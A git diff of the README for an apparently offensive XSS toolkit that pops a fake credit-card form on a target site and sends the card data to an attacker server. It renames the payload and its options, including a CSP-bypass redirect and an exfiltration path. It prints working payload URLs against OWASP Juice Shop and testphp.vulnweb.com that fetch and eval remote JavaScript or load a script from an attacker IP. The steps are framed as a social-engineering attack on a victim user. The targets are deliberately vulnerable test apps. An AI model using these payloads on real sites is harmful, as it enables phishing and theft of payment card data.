@@ -7,16 +7,18 @@ Typical use case scenarios:
   * B2C website
     * web shop
     * web support
+    * portal
+(ccphish.js options + names, if any changed 3x total)
     * public web
   * **NOTE**: if possible, leverage additional available functionality of the target web application to make the popup form appear (even) more convincing (e.g. using JavaScript, open the chat widget and display an appropriate phishing message to the victim user and display the form afterwards)
 
-The payload (`ccphish.js`) supports the following options:
+The payload (`phishCc.js`) supports the following options:
 
 * no CSP bypass - issue AJAX request (i.e. perform client-side redirect for data exfiltration)
 
   ```
   ...
-  let bypassCSP = false;
+  const serverRedirect = false;
   ...
   ```
 
@@ -24,7 +26,7 @@ The payload (`ccphish.js`) supports the following options:
 
   ```
   ...
-  let bypassCSP = true;
+  const serverRedirect = true;
   ...
   ```
 
@@ -32,7 +34,7 @@ The payload (`ccphish.js`) supports the following options:
 
   ```
   ...
-  let runOnce = true;
+  const runOnce = true;
   ...
   ```
 
@@ -40,7 +42,7 @@ The payload (`ccphish.js`) supports the following options:
 
 * *(live example - OWASP Juice Shop - DOM XSS)*
 
-    https://preview.owasp-juice.shop/#/search?q=%3Cimg%20src%20onerror%3D%22fetch(%27%2F%2Fraw.githubusercontent.com%2Flighthouseitsecurity%2FweaponizedXSS%2Frefs%2Fheads%2Fmain%2FCredCardPhishing%2FccphishLiveExample.js%27).then(r%3D%3Er.text().then(t%3D%3Eeval(t)))%3B%22%3E
+    https://preview.owasp-juice.shop/#/search?q=%3Cimg%20src%20onerror%3D%22fetch(%27%2F%2Fraw.githubusercontent.com%2Flighthouseitsecurity%2FweaponizedXSS%2Frefs%2Fheads%2Fmain%2FCredCardPhishing%2FphishCcLiveExample.js%27).then(r%3D%3Er.text().then(t%3D%3Eeval(t)))%3B%22%3E
 
 ## Test Environment
 
@@ -61,11 +63,15 @@ http://testphp.vulnweb.com/listproducts.php?cat=XSS_PAYLOAD_HERE
     * change logo (image + displayed dimensions)
     * modify CSS (scenario dependent)
 
-3. [setup exploit] change payload variable values (`ccphish.js`; `redir.php`)
+3. [setup exploit] change payload variable values (`phishCc.js`; `redir.php`)
 
-    `attWsPhishPath` - exfiltration web server URL (i.e. scheme + FQDN + port + path; use trailing slash)
+    `attVpsPath` - exfiltration web server base URI with path (i.e. scheme + FQDN + port + path; use trailing slash)
 
-    `bypassCSP` - use/do not use CSP bypass (true/false)
+    `attVpsPathinfoRedirect` - module for redirecting request
+
+    `attVpsPathinfoExfilCc` - module for exfiltrating credit card data
+
+    `serverRedirect` - use/do not use CSP bypass (true/false)
 
     `runOnce` - execute payload only once (true/false)
 
@@ -76,7 +82,7 @@ http://testphp.vulnweb.com/listproducts.php?cat=XSS_PAYLOAD_HERE
 5. [social engineering attack] victim user clicks link
 
     ```
-    http://testphp.vulnweb.com/listproducts.php?cat=<script src=http://192.168.5.5/ccphish.js></script>
+    http://testphp.vulnweb.com/listproducts.php?cat=<script src=http://192.168.5.5/phishCc.js></script>
     ```
 
     * **NOTES**:
